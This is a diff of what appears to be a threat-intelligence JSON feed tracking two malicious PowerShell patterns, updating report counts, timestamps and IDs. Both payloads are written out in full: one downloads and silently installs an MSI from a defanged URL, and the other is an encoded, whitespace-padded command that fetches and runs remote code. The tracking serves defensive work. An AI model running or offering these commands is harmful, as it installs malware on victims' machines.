@@ -898,9 +898,9 @@
   {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 22,
+    "ReportCount": 24,
     "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
-    "LastSeen": "2026-12-15T01:33:21.526000+00:00",
+    "LastSeen": "2026-12-15T03:10:45.431000+00:00",
     "ReportIds": [
       "cmxgedjhc03c70omlduo7clid",
       "cmxgw6lxv04400omlz0bn4amt",
@@ -923,7 +923,9 @@
       "cmxo0na7114rf0omlc4qe45hf",
       "cmxo0obth14u00omlztp5o7wh",
       "cmxo0rai614xj0omluj441las",
-      "cmxo12aay15230oml4gtbjv9s"
+      "cmxo12aay15230oml4gtbjv9s",
+      "cmxo4h17m15he0omlct1dlqay",
+      "cmxo4jjhc15i40omlal9rmes4"
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
@@ -1010,13 +1012,14 @@
   {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
-    "ReportCount": 3,
+    "ReportCount": 4,
     "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-15T02:56:47.344000+00:00",
+    "LastSeen": "2026-12-15T03:32:51.315000+00:00",
     "ReportIds": [
       "cmxntlacc13iy0omlcqxlfkvk",
       "cmxo26n9b15ah0omlmbma8jo7",
-      "cmxo41ktd15g60omlhl4rtw2b"
+      "cmxo41ktd15g60omlhl4rtw2b",
+      "cmxo5byjt15pe0omln1hv5gd8"
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
